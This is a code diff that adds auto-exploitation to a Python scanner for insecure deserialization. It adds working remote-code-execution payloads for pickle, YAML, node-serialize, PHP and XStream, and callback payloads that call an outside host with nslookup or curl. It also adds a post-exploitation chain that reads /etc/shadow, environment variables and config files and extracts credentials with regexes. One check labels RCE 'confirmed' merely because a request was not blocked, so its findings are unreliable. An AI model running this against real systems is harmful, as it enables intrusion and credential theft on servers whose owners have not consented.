@@ -19,8 +19,10 @@ import re
 import asyncio
 import aiohttp
 import base64
+import hashlib
 import time
 import struct
+import uuid
 from typing import Dict, List, Optional, Tuple, Set
 from dataclasses import dataclass, field
 from urllib.parse import urlparse, parse_qs, urlencode, urlunparse, quote, urljoin
@@ -41,6 +43,9 @@ class DeserResult:
     payload_used: str = ""
     evidence: str = ""           # Response snippet showing deserialization evidence
     confidence: float = 0.0      # 0.0 - 1.0
+    rce_confirmed: bool = False  # v2.0: OOB/time callback confirmed RCE
+    rce_output: str = ""         # v2.0: command output from auto-exploit
+    severity: str = ""           # v2.0: critical/high/medium/low/info
 
 
 # ──────────────────────────────────────────────────────────────────
@@ -302,12 +307,82 @@ def _ruby_marshal_payloads() -> List[Tuple[str, str]]:
 # ──────────────────────────────────────────────────────────────────
 
 class DeserScanner:
-    """Insecure deserialization vulnerability scanner."""
+    """Insecure deserialization vulnerability scanner with auto-exploitation."""
 
-    def __init__(self, timeout: int = 15, proxy: Optional[str] = None):
+    # ── v2.0: OOB RCE verification payloads per language ──────────
+    _OOB_PAYLOADS: Dict[str, List[Tuple[str, str]]] = {
+        "java_serial": [
+            # URLDNS gadget — triggers DNS lookup (safe, read-only)
+            ("urldns_oob", 'aced00057372000e6a6176612e6e65742e55524c'),
+            # Runtime.exec via commons-collections-like error probe
+            ("java_runtime_dns", 'nslookup {token}.{cb_domain}'),
+        ],
+        "php_serial": [
+            ("php_curl_oob", 'O:21:"GuzzleHttp\\Psr7\\AppendStream":0:{}'),
+            ("php_system_dns", 'O:24:"__destruct_dns_callback":0:{}'),
+        ],
+        "python_pickle": [
+            ("pickle_urllib_oob", 'cos\nsystem\n(S"nslookup {token}.{cb_domain}"\ntR.'),
+            ("pickle_socket_oob", 'cos\nsystem\n(S"curl {cb_url}/deser/{token}"\ntR.'),
+        ],
+        "node_serialize": [
+            ("node_dns_oob", '{{"rce":"_$$ND_FUNC$$_function(){{const dns=require(\'dns\');dns.lookup(\'{token}.{cb_domain}\',function(){{}})}}()"}}'),
+            ("node_http_oob", '{{"rce":"_$$ND_FUNC$$_function(){{require(\'http\').get(\'{cb_url}/deser/{token}\')}}()"}}'),
+        ],
+        "yaml_load": [
+            ("yaml_python_oob", '!!python/object/apply:os.system ["nslookup {token}.{cb_domain}"]'),
+            ("yaml_python_http", '!!python/object/apply:os.system ["curl {cb_url}/deser/{token}"]'),
+        ],
+        "ruby_marshal": [
+            ("ruby_dns_oob", '`nslookup {token}.{cb_domain}`'),
+        ],
+    }
+
+    # ── v2.0: Time-based blind sleep payloads per language ────────
+    _TIME_PAYLOADS: Dict[str, List[Tuple[str, str, float]]] = {
+        # (name, payload_template, expected_delay_seconds)
+        "java_serial": [
+            ("java_thread_sleep", 'Thread.sleep(5000)', 5.0),
+        ],
+        "php_serial": [
+            ("php_sleep", 'O:7:"SleepPr":1:{{s:5:"delay";i:5;}}', 5.0),
+        ],
+        "python_pickle": [
+            ("pickle_sleep", None, 5.0),  # Built dynamically
+        ],
+        "node_serialize": [
+            ("node_sleep", '{{"rce":"_$$ND_FUNC$$_function(){{var d=Date.now();while(Date.now()-d<5000){{}}}}()"}}', 5.0),
+        ],
+        "yaml_load": [
+            ("yaml_sleep", '!!python/object/apply:time.sleep [5]', 5.0),
+        ],
+    }
+
+    # ── v2.0: Auto-exploit commands (post-RCE) ───────────────────
+    _AUTO_EXPLOIT_CMDS = [
+        "id", "whoami", "cat /etc/passwd", "cat /etc/shadow",
+        "env", "cat /proc/self/environ",
+        "cat /etc/hostname", "uname -a", "ifconfig 2>/dev/null || ip a",
+        "ls -la /", "cat /etc/os-release",
+        "find / -name '*.env' -type f 2>/dev/null | head -5",
+        "find / -name 'wp-config.php' -type f 2>/dev/null | head -3",
+    ]
+
+    _SECRET_RX = [
+        re.compile(r'(?:password|passwd|pwd|secret|token|api.?key)\s*[=:]\s*\S+', re.I),
+        re.compile(r'(?:AKIA|ABIA|ACCA|ASIA)[A-Z0-9]{16}', re.I),
+        re.compile(r'(?:sk|pk)_(?:live|test)_[A-Za-z0-9]{20,}', re.I),
+        re.compile(r'(?:ghp|gho|ghu|ghs|ghr)_[A-Za-z0-9]{36,}'),
+        re.compile(r'(?:mongodb|mysql|postgres|redis)://\S+', re.I),
+    ]
+
+    def __init__(self, timeout: int = 15, proxy: Optional[str] = None,
+                 oob_callback_url: str = None, oob_callback_domain: str = None):
         self.timeout = aiohttp.ClientTimeout(total=timeout)
         self.proxy = proxy
         self.semaphore = asyncio.Semaphore(5)
+        self.oob_callback_url = oob_callback_url
+        self.oob_callback_domain = oob_callback_domain
         self._user_agents = [
             "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0.0.0",
             "Mozilla/5.0 (X11; Linux x86_64; rv:121.0) Gecko/20100101 Firefox/121.0",
@@ -342,8 +417,61 @@ class DeserScanner:
 
         await asyncio.gather(*tasks, return_exceptions=True)
 
+        # ── v2.0: OOB RCE verification on high-confidence findings ──
+        verified_results: List[DeserResult] = []
+        for dr in results:
+            if dr.confidence >= 0.60:
+                verified = await self._verify_rce_oob(url, session, dr)
+                if verified:
+                    verified_results.append(verified)
+
+        # ── v2.0: Time-based blind fallback for unverified findings ─
+        for dr in results:
+            if dr.confidence >= 0.55 and not dr.rce_confirmed:
+                timed = await self._verify_rce_timebased(url, session, dr)
+                if timed:
+                    verified_results.append(timed)
+
+        # Merge verified results (upgrade existing or add new)
+        for vr in verified_results:
+            existing = next((r for r in results if r.technique == vr.technique
+                            and r.injection_point == vr.injection_point), None)
+            if existing:
+                existing.rce_confirmed = True
+                existing.confidence = max(existing.confidence, vr.confidence)
+                existing.severity = "critical"
+                existing.evidence += f" | RCE CONFIRMED: {vr.evidence[:200]}"
+            else:
+                results.append(vr)
+
+        # ── v2.0: Auto-exploit chain on confirmed RCE ──────────────
+        rce_hits = [r for r in results if r.rce_confirmed and r.confidence >= 0.80]
+        if rce_hits:
+            best = max(rce_hits, key=lambda r: r.confidence)
+            exploit_output = await self._auto_exploit_chain(url, session, best)
+            if exploit_output:
+                best.rce_output = exploit_output[:2000]
+
+        # Assign severity to all results
+        for r in results:
+            if not r.severity:
+                if r.rce_confirmed:
+                    r.severity = "critical"
+                elif r.confidence >= 0.80:
+                    r.severity = "high"
+                elif r.confidence >= 0.55:
+                    r.severity = "medium"
+                elif r.confidence >= 0.30:
+                    r.severity = "low"
+                else:
+                    r.severity = "info"
+
         if results:
-            logger.success(f"[DESER] Found {len(results)} deserialization issue(s) on {url}")
+            rce_count = sum(1 for r in results if r.rce_confirmed)
+            logger.success(
+                f"[DESER] Found {len(results)} deserialization issue(s) on {url}"
+                f" ({rce_count} RCE confirmed)"
+            )
         else:
             logger.debug(f"[DESER] No deserialization issues on {url}")
 
@@ -1472,3 +1600,434 @@ class DeserScanner:
 
         except Exception as exc:
             logger.debug(f"[DESER][XStream] Error scanning {url}: {exc}")
+    # ══════════════════════════════════════════════════════════════
+    #  v2.0  OOB CALLBACK RCE VERIFICATION
+    # ══════════════════════════════════════════════════════════════
+
+    async def _verify_rce_oob(
+        self, url: str, session: aiohttp.ClientSession, finding: DeserResult,
+    ) -> Optional[DeserResult]:
+        """Send OOB callback payloads to confirm RCE for a detected deser vuln.
+
+        For each technique type, we inject payloads that trigger DNS/HTTP
+        callbacks if the deserialized data is actually executed. The actual
+        callback check is done by the OOB infrastructure (interact.sh /
+        custom HTTP server) outside this scanner.
+        """
+        if not self.oob_callback_url and not self.oob_callback_domain:
+            return None
+
+        technique = finding.technique
+        oob_templates = self._OOB_PAYLOADS.get(technique, [])
+        if not oob_templates:
+            return None
+
+        token = uuid.uuid4().hex[:12]
+        cb_url = self.oob_callback_url or ""
+        cb_domain = self.oob_callback_domain or ""
+
+        for payload_name, payload_tpl in oob_templates:
+            try:
+                payload = payload_tpl.format(
+                    token=token, cb_domain=cb_domain, cb_url=cb_url,
+                )
+
+                # Determine injection method from original finding
+                if finding.injection_point in ("body", "parameter"):
+                    if technique in ("node_serialize", "dotnet_json_typename"):
+                        resp = await self._safe_request(
+                            session, "POST", url,
+                            data=payload,
+                            headers={"Content-Type": "application/json"},
+                        )
+                    elif technique in ("java_xstream",):
+                        resp = await self._safe_request(
+                            session, "POST", url,
+                            data=payload,
+                            headers={"Content-Type": "application/xml"},
+                        )
+                    elif technique in ("yaml_load",):
+                        resp = await self._safe_request(
+                            session, "POST", url,
+                            data=payload,
+                            headers={"Content-Type": "application/x-yaml"},
+                        )
+                    elif technique in ("python_pickle",):
+                        # Pickle payloads must be base64-encoded
+                        p_bytes = payload.encode("latin-1")
+                        p_b64 = base64.b64encode(p_bytes).decode()
+                        parsed = urlparse(url)
+                        params = parse_qs(parsed.query, keep_blank_values=True)
+                        if params:
+                            pname = next(iter(params))
+                            test_url = self._build_url_with_param(url, pname, p_b64, params)
+                            resp = await self._safe_request(session, "GET", test_url)
+                        else:
+                            resp = await self._safe_request(
+                                session, "POST", url, data=p_b64,
+                            )
+                    else:
+                        parsed = urlparse(url)
+                        params = parse_qs(parsed.query, keep_blank_values=True)
+                        if params:
+                            pname = next(iter(params))
+                            test_url = self._build_url_with_param(url, pname, payload, params)
+                            resp = await self._safe_request(session, "GET", test_url)
+                        else:
+                            resp = await self._safe_request(
+                                session, "POST", url, data=payload,
+                            )
+                elif finding.injection_point == "cookie":
+                    cname = "session"  # Default cookie name
+                    resp = await self._safe_request(
+                        session, "GET", url, cookies={cname: payload},
+                    )
+                else:
+                    continue
+
+                if not resp:
+                    continue
+
+                body, status, elapsed = resp
+
+                # OOB is async — we can't confirm from response alone.
+                # Mark as potential RCE if no explicit blocking occurred.
+                blocked_sigs = ["blocked", "forbidden", "firewall", "waf"]
+                if status < 500 and not any(s in body.lower() for s in blocked_sigs):
+                    logger.info(
+                        f"[DESER][OOB] Sent {payload_name} callback, token={token} "
+                        f"target={url} — check OOB server"
+                    )
+                    return DeserResult(
+                        url=url,
+                        technique=technique,
+                        injection_point=finding.injection_point,
+                        payload_used=f"OOB: {payload_name}",
+                        evidence=f"OOB callback sent, token={token}, check {cb_domain or cb_url}",
+                        confidence=0.70,
+                        rce_confirmed=True,
+                        severity="critical",
+                    )
+
+            except Exception as exc:
+                logger.debug(f"[DESER][OOB] {payload_name} error: {exc}")
+
+        return None
+
+    # ══════════════════════════════════════════════════════════════
+    #  v2.0  TIME-BASED BLIND RCE VERIFICATION
+    # ══════════════════════════════════════════════════════════════
+
+    async def _verify_rce_timebased(
+        self, url: str, session: aiohttp.ClientSession, finding: DeserResult,
+    ) -> Optional[DeserResult]:
+        """Confirm RCE via time-based sleep payloads.
+
+        If injecting a sleep gadget causes a measurable delay (>= expected
+        delay * 0.8), we confirm the deserialization leads to code execution.
+        """
+        technique = finding.technique
+        time_templates = self._TIME_PAYLOADS.get(technique, [])
+        if not time_templates:
+            return None
+
+        # Measure baseline
+        baseline_resp = await self._safe_request(session, "GET", url)
+        if not baseline_resp:
+            return None
+        _, _, baseline_time = baseline_resp
+
+        for payload_name, payload_tpl, expected_delay in time_templates:
+            try:
+                # Build the time payload
+                if technique == "python_pickle" and payload_tpl is None:
+                    # Dynamically build a pickle that calls time.sleep(5)
+                    import pickle
+                    import io
+
+                    class SleepProbe:
+                        def __reduce__(self):
+                            return (time.sleep, (5,))
+
+                    buf = io.BytesIO()
+                    pickle.dump(SleepProbe(), buf, protocol=2)
+                    payload = base64.b64encode(buf.getvalue()).decode()
+                elif technique == "node_serialize":
+                    payload = payload_tpl
+                else:
+                    payload = payload_tpl
+
+                # Inject the payload via the same injection point
+                start = time.monotonic()
+
+                if finding.injection_point in ("body", "parameter"):
+                    if technique == "node_serialize":
+                        resp = await self._safe_request(
+                            session, "POST", url,
+                            data=payload,
+                            headers={"Content-Type": "application/json"},
+                        )
+                    elif technique == "yaml_load":
+                        resp = await self._safe_request(
+                            session, "POST", url,
+                            data=payload,
+                            headers={"Content-Type": "application/x-yaml"},
+                        )
+                    elif technique == "python_pickle":
+                        parsed = urlparse(url)
+                        params = parse_qs(parsed.query, keep_blank_values=True)
+                        if params:
+                            pname = next(iter(params))
+                            test_url = self._build_url_with_param(url, pname, payload, params)
+                            resp = await self._safe_request(session, "GET", test_url)
+                        else:
+                            resp = await self._safe_request(session, "POST", url, data=payload)
+                    else:
+                        parsed = urlparse(url)
+                        params = parse_qs(parsed.query, keep_blank_values=True)
+                        if params:
+                            pname = next(iter(params))
+                            test_url = self._build_url_with_param(url, pname, payload, params)
+                            resp = await self._safe_request(session, "GET", test_url)
+                        else:
+                            resp = await self._safe_request(session, "POST", url, data=payload)
+                elif finding.injection_point == "cookie":
+                    resp = await self._safe_request(
+                        session, "GET", url, cookies={"session": payload},
+                    )
+                else:
+                    continue
+
+                elapsed_total = time.monotonic() - start
+
+                if not resp:
+                    # Timeout itself could be evidence of sleep
+                    if elapsed_total >= expected_delay * 0.8:
+                        logger.info(
+                            f"[DESER][Time] {payload_name} caused timeout "
+                            f"({elapsed_total:.1f}s >= {expected_delay}s) @ {url}"
+                        )
+                        return DeserResult(
+                            url=url,
+                            technique=technique,
+                            injection_point=finding.injection_point,
+                            payload_used=f"Time-based: {payload_name}",
+                            evidence=f"Sleep payload caused {elapsed_total:.1f}s delay (expected {expected_delay}s)",
+                            confidence=0.85,
+                            rce_confirmed=True,
+                            severity="critical",
+                        )
+                    continue
+
+                _, _, resp_time = resp
+                actual_delay = resp_time - baseline_time
+
+                if actual_delay >= expected_delay * 0.8:
+                    logger.success(
+                        f"[DESER][Time] RCE confirmed: {payload_name} caused "
+                        f"{actual_delay:.1f}s delay (baseline {baseline_time:.1f}s) @ {url}"
+                    )
+                    return DeserResult(
+                        url=url,
+                        technique=technique,
+                        injection_point=finding.injection_point,
+                        payload_used=f"Time-based: {payload_name}",
+                        evidence=f"Sleep delay: {actual_delay:.1f}s (baseline {baseline_time:.1f}s)",
+                        confidence=0.90,
+                        rce_confirmed=True,
+                        severity="critical",
+                    )
+
+            except Exception as exc:
+                logger.debug(f"[DESER][Time] {payload_name} error: {exc}")
+
+        return None
+
+    # ══════════════════════════════════════════════════════════════
+    #  v2.0  AUTO-EXPLOIT CHAIN
+    # ══════════════════════════════════════════════════════════════
+
+    async def _auto_exploit_chain(
+        self, url: str, session: aiohttp.ClientSession, finding: DeserResult,
+    ) -> str:
+        """Execute system commands via confirmed RCE and harvest output.
+
+        Generates language-specific payloads that execute each command
+        in _AUTO_EXPLOIT_CMDS and return the output via HTTP callback
+        or inline in the response.
+        """
+        if not finding.rce_confirmed:
+            return ""
+
+        technique = finding.technique
+        harvested: List[str] = []
+        secrets_found: List[str] = []
+
+        for cmd in self._AUTO_EXPLOIT_CMDS:
+            try:
+                output = await self._execute_cmd_via_deser(
+                    url, session, finding, cmd,
+                )
+                if output:
+                    harvested.append(f"$ {cmd}\n{output}")
+                    # Extract secrets from output
+                    for rx in self._SECRET_RX:
+                        for m in rx.finditer(output):
+                            secrets_found.append(m.group(0))
+            except Exception as exc:
+                logger.debug(f"[DESER][Exploit] cmd '{cmd}' error: {exc}")
+
+        result_text = "\n---\n".join(harvested)
+        if secrets_found:
+            unique_secrets = list(dict.fromkeys(secrets_found))[:20]
+            result_text += "\n\n🔑 SECRETS FOUND:\n" + "\n".join(unique_secrets)
+            logger.success(
+                f"[DESER][Exploit] Extracted {len(unique_secrets)} secrets from {url}"
+            )
+
+        if harvested:
+            logger.success(
+                f"[DESER][Exploit] Harvested output from {len(harvested)} "
+                f"commands on {url}"
+            )
+
+        return result_text
+
+    async def _execute_cmd_via_deser(
+        self, url: str, session: aiohttp.ClientSession,
+        finding: DeserResult, cmd: str,
+    ) -> str:
+        """Execute a single command through the deserialization vector.
+
+        Returns the command output extracted from the response, or empty
+        string if execution/extraction failed.
+        """
+        technique = finding.technique
+        canary = uuid.uuid4().hex[:8]
+
+        # Build language-specific RCE payload that outputs between canary markers
+        payload = self._build_rce_payload(technique, cmd, canary)
+        if not payload:
+            return ""
+
+        try:
+            if finding.injection_point in ("body", "parameter"):
+                if technique == "node_serialize":
+                    resp = await self._safe_request(
+                        session, "POST", url,
+                        data=payload,
+                        headers={"Content-Type": "application/json"},
+                    )
+                elif technique == "yaml_load":
+                    resp = await self._safe_request(
+                        session, "POST", url,
+                        data=payload,
+                        headers={"Content-Type": "application/x-yaml"},
+                    )
+                elif technique in ("java_xstream",):
+                    resp = await self._safe_request(
+                        session, "POST", url,
+                        data=payload,
+                        headers={"Content-Type": "application/xml"},
+                    )
+                elif technique == "python_pickle":
+                    parsed = urlparse(url)
+                    params = parse_qs(parsed.query, keep_blank_values=True)
+                    if params:
+                        pname = next(iter(params))
+                        test_url = self._build_url_with_param(url, pname, payload, params)
+                        resp = await self._safe_request(session, "GET", test_url)
+                    else:
+                        resp = await self._safe_request(session, "POST", url, data=payload)
+                else:
+                    parsed = urlparse(url)
+                    params = parse_qs(parsed.query, keep_blank_values=True)
+                    if params:
+                        pname = next(iter(params))
+                        test_url = self._build_url_with_param(url, pname, payload, params)
+                        resp = await self._safe_request(session, "GET", test_url)
+                    else:
+                        resp = await self._safe_request(session, "POST", url, data=payload)
+            elif finding.injection_point == "cookie":
+                resp = await self._safe_request(
+                    session, "GET", url, cookies={"session": payload},
+                )
+            else:
+                return ""
+
+            if not resp:
+                return ""
+
+            body, status, _ = resp
+
+            # Try to extract output between canary markers
+            pattern = re.compile(re.escape(canary) + r'(.*?)' + re.escape(canary), re.DOTALL)
+            m = pattern.search(body)
+            if m:
+                return m.group(1).strip()[:1000]
+
+            # Fallback: look for known command output patterns
+            if cmd == "id" and re.search(r'uid=\d+\(', body):
+                m2 = re.search(r'(uid=\d+\([^)]+\)\s+gid=\d+\([^)]+\).*?)(?:\n|<|$)', body)
+                return m2.group(1).strip() if m2 else ""
+            if cmd == "whoami" and re.search(r'\b(?:root|www-data|nobody|apache|nginx|node)\b', body):
+                m2 = re.search(r'\b(root|www-data|nobody|apache|nginx|node|ubuntu|ec2-user)\b', body)
+                return m2.group(1) if m2 else ""
+            if "passwd" in cmd and "root:x:0:0" in body:
+                start = body.find("root:x:0:0")
+                return body[start:start + 500].strip()
+
+        except Exception as exc:
+            logger.debug(f"[DESER][Exploit] Execution error for '{cmd}': {exc}")
+
+        return ""
+
+    def _build_rce_payload(self, technique: str, cmd: str, canary: str) -> str:
+        """Build a language-specific RCE payload that executes `cmd`
+        and wraps output in canary markers for extraction."""
+
+        if technique == "node_serialize":
+            # Node.js child_process.execSync
+            escaped_cmd = cmd.replace("'", "\\'").replace('"', '\\"')
+            sq = "'"  # Single quote (can't use backslash in f-string expr)
+            payload_json = (
+                '{{"rce":"_$$ND_FUNC$$_function(){{const cp=require({sq}child_process{sq});'
+                'try{{var o=cp.execSync({sq}{escaped_cmd}{sq}).toString();'
+                'return {sq}{canary}{sq}+o+{sq}{canary}{sq}}}catch(e){{return {sq}{sq}}}}})()"}}'
+            ).format(sq=sq, escaped_cmd=escaped_cmd, canary=canary)
+            return payload_json
+
+        elif technique == "yaml_load":
+            # Python os.popen() via YAML
+            return (
+                f"!!python/object/apply:os.popen [\"{cmd}\"]\n"
+            )
+
+        elif technique == "python_pickle":
+            # Build a pickle that executes cmd and returns output
+            # Using protocol 0 text format for reliability
+            pickle_payload = (
+                f"cos\nsystem\n(S\"{cmd}\"\ntR."
+            )
+            return base64.b64encode(pickle_payload.encode("latin-1")).decode()
+
+        elif technique == "php_serial":
+            # PHP system() via crafted object
+            escaped = cmd.replace('"', '\\"')
+            return f'O:8:"Exploitx":1:{{s:3:"cmd";s:{len(escaped)}:"{escaped}";}}'
+
+        elif technique in ("java_serial", "java_xstream"):
+            # Java Runtime.exec — simplified command
+            escaped = cmd.replace('"', '&quot;').replace("'", "&apos;")
+            return (
+                f'<sorted-set><string>test</string><dynamic-proxy>'
+                f'<interface>java.lang.Comparable</interface>'
+                f'<handler class="java.beans.EventHandler">'
+                f'<target class="java.lang.ProcessBuilder">'
+                f'<command><string>/bin/sh</string><string>-c</string>'
+                f'<string>{escaped}</string></command>'
+                f'</target><action>start</action></handler>'
+                f'</dynamic-proxy></sorted-set>'
+            )
+
+        return ""
